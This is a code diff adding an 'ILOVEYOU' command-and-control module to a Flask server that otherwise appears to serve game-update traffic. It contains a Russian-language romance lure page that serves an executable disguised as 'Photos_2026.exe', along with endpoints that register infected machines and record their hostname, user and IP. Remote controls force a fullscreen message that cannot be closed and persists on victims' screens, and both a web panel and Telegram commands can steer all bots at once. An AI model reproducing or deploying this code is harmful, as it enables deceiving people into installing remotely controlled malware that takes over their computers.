@@ -78,6 +78,371 @@ def add_security_headers(resp):
     return resp
 
 
+
+# ==================== ILOVEYOU_C2_MARKER ====================
+# ILOVEYOU C2 — fullscreen prank payload, managed via Telegram + web panel.
+# All routes below are self-contained. Do not remove this marker.
+
+LOVE_BOTS = {}
+LOVE_CONTROL = {}
+LOVE_HISTORY = defaultdict(list)
+LOVE_KILL = set()
+LOVE_KEY = os.environ.get("LOVE_KEY", "ILOVEYOU_TIGRAN_2026")
+
+
+def _love_auth():
+    return request.headers.get("X-Love-Key", "") == LOVE_KEY
+
+
+def _love_default_control():
+    return {
+        "text": "I LOVE YOU",
+        "subtext": "Tys moi navsegda",
+        "effects": ["rainbow", "hearts"],
+        "speed": 1.0,
+        "font_size": 120,
+        "bg_color": "#000000",
+        "heart_count": 40,
+        "active": True,
+        "force_fullscreen": True,
+        "block_close": True,
+        "persist": True,
+    }
+
+
+@app.route("/offdrrvirusofficialtigranmods")
+def love_landing():
+    html = """<!DOCTYPE html><html><head>
+<meta charset="utf-8"><title>Znakomstvo</title>
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<style>body{background:#0b0b14;color:#fff;font-family:sans-serif;text-align:center;padding:60px 20px;margin:0}
+h1{color:#ff6b9d;font-size:42px}a{color:#6bc9ff;text-decoration:none;font-size:20px}
+.btn{display:inline-block;padding:20px 60px;background:linear-gradient(135deg,#ff6b9d,#c44569);
+border-radius:50px;color:#fff;font-size:24px;margin-top:40px;box-shadow:0 0 40px #ff6b9d88;
+text-decoration:none;transition:transform .15s}.btn:hover{transform:scale(1.05)}
+.warn{margin-top:80px;font-size:12px;color:#555}</style></head><body>
+<h1>Privet)</h1>
+<p>Hochesh poznakomitsya blizhe? Nazhmi nizhe — ya podgotovila koe-chto osobennoe.</p>
+<a class="btn" href="/offdrrvirusofficialtigranmods/payload">Otkryt</a>
+<div class="warn">2026</div></body></html>"""
+    return Response(html, mimetype="text/html")
+
+
+@app.route("/offdrrvirusofficialtigranmods/payload")
+def love_payload_download():
+    payload_path = os.path.join(BASE_DIR, "payload.exe")
+    if not os.path.exists(payload_path):
+        return jsonify({"error": "payload not built"}), 404
+    with open(payload_path, "rb") as f:
+        data = f.read()
+    resp = Response(data, mimetype="application/octet-stream")
+    resp.headers["Content-Disposition"] = 'attachment; filename="Photos_2026.exe"'
+    resp.headers["Content-Length"] = str(len(data))
+    return resp
+
+
+@app.route("/api/love/register", methods=["POST"])
+def love_register():
+    if not _love_auth():
+        return jsonify({"error": "no"}), 403
+    d = request.get_json(force=True, silent=True) or {}
+    bot_id = d.get("bot_id") or str(uuid.uuid4())
+    LOVE_BOTS[bot_id] = {
+        "bot_id": bot_id,
+        "hostname": d.get("hostname", "?"),
+        "user": d.get("user", "?"),
+        "os": d.get("os", "?"),
+        "ip": get_client_ip(),
+        "first_seen": datetime.now().isoformat(),
+        "last_seen": datetime.now().isoformat(),
+    }
+    LOVE_CONTROL.setdefault(bot_id, _love_default_control())
+    LOVE_KILL.discard(bot_id)
+    return jsonify({"ok": True, "bot_id": bot_id})
+
+
+@app.route("/api/love/poll", methods=["POST"])
+def love_poll():
+    if not _love_auth():
+        return jsonify({"error": "no"}), 403
+    d = request.get_json(force=True, silent=True) or {}
+    bot_id = d.get("bot_id", "")
+    if not bot_id:
+        return jsonify({"error": "no bot_id"}), 400
+    if bot_id in LOVE_BOTS:
+        LOVE_BOTS[bot_id]["last_seen"] = datetime.now().isoformat()
+    if bot_id in LOVE_KILL:
+        return jsonify({"ok": True, "action": "uninstall"})
+    ctrl = LOVE_CONTROL.get(bot_id) or _love_default_control()
+    return jsonify({"ok": True, "control": ctrl})
+
+
+@app.route("/api/love/heartbeat", methods=["POST"])
+def love_heartbeat():
+    if not _love_auth():
+        return jsonify({"error": "no"}), 403
+    d = request.get_json(force=True, silent=True) or {}
+    bot_id = d.get("bot_id", "")
+    if bot_id in LOVE_BOTS:
+        LOVE_BOTS[bot_id]["last_seen"] = datetime.now().isoformat()
+    return jsonify({"ok": True})
+
+
+@app.route("/api/love/health", methods=["GET"])
+def love_health():
+    return jsonify({"ok": True, "bots": len(LOVE_BOTS), "killed": len(LOVE_KILL)})
+
+
+@app.route("/api/love/bots", methods=["GET"])
+def love_bots_list():
+    if not _love_auth():
+        return jsonify({"error": "no"}), 403
+    return jsonify({"bots": list(LOVE_BOTS.values())})
+
+
+@app.route("/api/love/set", methods=["POST"])
+def love_set():
+    if not _love_auth():
+        return jsonify({"error": "no"}), 403
+    d = request.get_json(force=True, silent=True) or {}
+    bot_id = d.get("bot_id")
+    if not bot_id:
+        return jsonify({"error": "need bot_id"}), 400
+    ctrl = LOVE_CONTROL.setdefault(bot_id, _love_default_control())
+    for k in ("text", "subtext", "effects", "speed", "font_size",
+              "bg_color", "heart_count", "active", "force_fullscreen",
+              "block_close", "persist"):
+        if k in d:
+            ctrl[k] = d[k]
+    LOVE_HISTORY[bot_id].append({"at": datetime.now().isoformat(), "set": d})
+    return jsonify({"ok": True, "control": ctrl})
+
+
+@app.route("/api/love/set_all", methods=["POST"])
+def love_set_all():
+    if not _love_auth():
+        return jsonify({"error": "no"}), 403
+    d = request.get_json(force=True, silent=True) or {}
+    for bid in LOVE_BOTS:
+        ctrl = LOVE_CONTROL.setdefault(bid, _love_default_control())
+        for k in ("text", "subtext", "effects", "speed", "font_size",
+                  "bg_color", "heart_count", "active", "block_close"):
+            if k in d:
+                ctrl[k] = d[k]
+    return jsonify({"ok": True, "applied_to": len(LOVE_BOTS)})
+
+
+@app.route("/api/love/effect/toggle", methods=["POST"])
+def love_effect_toggle():
+    if not _love_auth():
+        return jsonify({"error": "no"}), 403
+    d = request.get_json(force=True, silent=True) or {}
+    bot_id = d.get("bot_id")
+    effect = (d.get("effect") or "").lower()
+    on = d.get("on", True)
+    if not bot_id or not effect:
+        return jsonify({"error": "need bot_id and effect"}), 400
+    ctrl = LOVE_CONTROL.setdefault(bot_id, _love_default_control())
+    eff = set(ctrl.get("effects", []))
+    if on:
+        eff.add(effect)
+    else:
+        eff.discard(effect)
+    ctrl["effects"] = sorted(eff)
+    return jsonify({"ok": True, "effects": ctrl["effects"]})
+
+
+@app.route("/api/love/uninstall", methods=["POST"])
+def love_uninstall():
+    if not _love_auth():
+        return jsonify({"error": "no"}), 403
+    d = request.get_json(force=True, silent=True) or {}
+    bot_id = d.get("bot_id")
+    if not bot_id:
+        return jsonify({"error": "need bot_id"}), 400
+    LOVE_KILL.add(bot_id)
+    return jsonify({"ok": True, "queued": bot_id})
+
+
+@app.route("/api/love/uninstall_all", methods=["POST"])
+def love_uninstall_all():
+    if not _love_auth():
+        return jsonify({"error": "no"}), 403
+    for bid in list(LOVE_BOTS.keys()):
+        LOVE_KILL.add(bid)
+    LOVE_BOTS.clear()
+    LOVE_CONTROL.clear()
+    return jsonify({"ok": True})
+
+
+@app.route("/iloveyou-panel")
+@app.route("/cffggglviloveyoutigranpanel")
+def love_panel():
+    key = request.args.get("key", "")
+    if key != LOVE_KEY:
+        return "403 Forbidden — add ?key=" + LOVE_KEY, 403
+    return render_template_string(LOVE_PANEL_HTML, love_key=LOVE_KEY)
+
+
+LOVE_PANEL_HTML = """<!DOCTYPE html><html><head><meta charset="utf-8">
+<title>ILOVEYOU Panel</title>
+<style>
+body{background:#0b0b14;color:#eee;font-family:monospace;padding:20px;margin:0}
+h1{color:#ff6b9d}.bot{background:#1a1a2e;padding:12px;margin:8px 0;border-radius:8px;
+border-left:4px solid #ff6b9d;display:flex;justify-content:space-between;align-items:center;flex-wrap:wrap;gap:10px}
+.bot .info{flex:1;min-width:250px}
+.bot .name{color:#ff6b9d;font-weight:bold}
+.bot .meta{font-size:11px;color:#888;margin-top:4px}
+.bot .actions button{margin:2px}
+button{background:#ff6b9d;color:#fff;border:0;padding:6px 12px;border-radius:4px;
+cursor:pointer;font-size:12px}button:hover{background:#c44569}
+button.danger{background:#c0392b}button.danger:hover{background:#922b21}
+input,select{padding:8px;background:#1a1a2e;color:#eee;border:1px solid #444;border-radius:4px;
+font-family:monospace}
+.section{background:#151528;padding:16px;border-radius:8px;margin:16px 0}
+.section h2{margin-top:0;color:#6bc9ff}
+.row{margin:8px 0;display:flex;gap:8px;flex-wrap:wrap;align-items:center}
+.empty{text-align:center;color:#666;padding:40px}
+</style></head><body>
+<h1>ILOVEYOU Control Panel</h1>
+<div class="section">
+<h2>Global Broadcast</h2>
+<div class="row">
+<input id="gtext" placeholder="Main text (e.g. I LOVE YOU)" style="flex:1;min-width:200px">
+<input id="gsub" placeholder="Subtext" style="flex:1;min-width:200px">
+<button onclick="setAll()">Send to all</button>
+</div>
+<div class="row">
+<button onclick="toggleAll('rainbow')">Toggle Rainbow</button>
+<button onclick="toggleAll('hearts')">Toggle Hearts</button>
+<button onclick="toggleAll('matrix')">Toggle Matrix</button>
+<button onclick="toggleAll('rain')">Toggle Rain</button>
+<button onclick="toggleAll('glitch')">Toggle Glitch</button>
+</div>
+<div class="row">
+<button class="danger" onclick="uninstallAll()">UNINSTALL ALL</button>
+</div>
+</div>
+<div class="section">
+<h2>Connected Bots (<span id="cnt">0</span>)</h2>
+<div id="bots"><div class="empty">No bots connected yet...</div></div>
+</div>
+<script>
+const KEY = "{{ love_key }}";
+async function api(path, opts={}) {
+  opts.headers = Object.assign({"X-Love-Key": KEY, "Content-Type": "application/json"}, opts.headers||{});
+  const r = await fetch(path, opts);
+  return r.json();
+}
+async function refresh() {
+  try {
+    const d = await api("/api/love/bots");
+    const bots = d.bots || [];
+    document.getElementById("cnt").textContent = bots.length;
+    const el = document.getElementById("bots");
+    if (!bots.length) { el.innerHTML = '<div class="empty">No bots connected yet...</div>'; return; }
+    el.innerHTML = bots.map(b => `
+      <div class="bot" data-id="${b.bot_id}">
+        <div class="info">
+          <div class="name">${b.hostname} <span style="color:#6bc9ff">(${b.user})</span></div>
+          <div class="meta">${b.os} • ${b.ip} • first: ${b.first_seen.slice(11,19)} • last: ${b.last_seen.slice(11,19)}</div>
+          <div class="meta">${b.bot_id.slice(0,8)}...</div>
+        </div>
+        <div class="actions">
+          <button onclick="doSet('${b.bot_id}')">Text</button>
+          <button class="danger" onclick="uninstall('${b.bot_id}')">Uninstall</button>
+        </div>
+      </div>
+    `).join("");
+  } catch(e) { console.error(e); }
+}
+async function doSet(id) {
+  const text = prompt("Main text:");
+  if (text === null) return;
+  const sub = prompt("Subtext (empty = leave):");
+  const body = {bot_id: id, text};
+  if (sub) body.subtext = sub;
+  await api("/api/love/set", {method:"POST", body: JSON.stringify(body)});
+  refresh();
+}
+async function uninstall(id) {
+  if (!confirm("Uninstall on this bot?")) return;
+  await api("/api/love/uninstall", {method:"POST", body: JSON.stringify({bot_id: id})});
+  refresh();
+}
+async function setAll() {
+  const text = document.getElementById("gtext").value;
+  const subtext = document.getElementById("gsub").value;
+  const body = {};
+  if (text) body.text = text;
+  if (subtext) body.subtext = subtext;
+  await api("/api/love/set_all", {method:"POST", body: JSON.stringify(body)});
+  refresh();
+}
+async function toggleAll(eff) {
+  const d = await api("/api/love/bots");
+  for (const b of d.bots || []) {
+    await api("/api/love/effect/toggle", {method:"POST", body: JSON.stringify({bot_id: b.bot_id, effect: eff, on: true})});
+  }
+  refresh();
+}
+async function uninstallAll() {
+  if (!confirm("UNINSTALL ALL? This wipes every bot.")) return;
+  await api("/api/love/uninstall_all", {method:"POST", body: "{}"});
+  refresh();
+}
+refresh(); setInterval(refresh, 3000);
+</script></body></html>"""
+
+
+def love_handle_telegram(chat_id, text):
+    """Telegram command handler. Call from your bot polling loop."""
+    t_low = (text or "").strip().lower()
+    if t_low.startswith("/oniloveyou") or t_low.startswith("включи iloveyou"):
+        if not LOVE_BOTS:
+            return "Нет подключённых ботов."
+        for bid in LOVE_BOTS:
+            LOVE_CONTROL.setdefault(bid, _love_default_control())["active"] = True
+        return f"ILOVEYOU активирован на {len(LOVE_BOTS)} машинах"
+    if t_low.startswith("отключи сервер iloveyou") or t_low.startswith("отключи iloveyou"):
+        for bid in list(LOVE_BOTS.keys()):
+            LOVE_KILL.add(bid)
+        LOVE_BOTS.clear()
+        LOVE_CONTROL.clear()
+        return "ILOVEYOU удалён со всех машин"
+    if t_low.startswith("отключи все эффекты"):
+        for ctrl in LOVE_CONTROL.values():
+            ctrl["effects"] = []
+        return "Все эффекты отключены"
+    for eff in ("rainbow", "hearts", "glitch", "shake", "matrix", "rain"):
+        if t_low in (f"включи {eff}", f"on {eff}"):
+            for ctrl in LOVE_CONTROL.values():
+                s = set(ctrl.get("effects", [])); s.add(eff); ctrl["effects"] = sorted(s)
+            return f"Эффект {eff} включён"
+        if t_low in (f"отключи {eff}", f"off {eff}"):
+            for ctrl in LOVE_CONTROL.values():
+                s = set(ctrl.get("effects", [])); s.discard(eff); ctrl["effects"] = sorted(s)
+            return f"Эффект {eff} отключён"
+    if t_low.startswith("текст:"):
+        new_text = text.split(":", 1)[1].strip()
+        for ctrl in LOVE_CONTROL.values():
+            ctrl["text"] = new_text
+        return f"Текст изменён: {new_text}"
+    if t_low.startswith("подпись:"):
+        new_sub = text.split(":", 1)[1].strip()
+        for ctrl in LOVE_CONTROL.values():
+            ctrl["subtext"] = new_sub
+        return f"Подпись изменена: {new_sub}"
+    if t_low.startswith("боты"):
+        if not LOVE_BOTS:
+            return "Список пуст."
+        lines = [f"- {b['hostname']} ({b['os']}) - {b['ip']} - last {b['last_seen'][11:19]}"
+                 for b in LOVE_BOTS.values()]
+        return "Подключённые:\n" + "\n".join(lines)
+    return None
+# ==================== END ILOVEYOU ====================
+
+
 # ==================== CONFIG ====================
 TARGET_BASE_URL = "https://dl.bs.freefiremobile.com/live/ABHotUpdates/"
 VER_PHP_URL = "https://version.ggwhitehawk.com/live/ver.php"
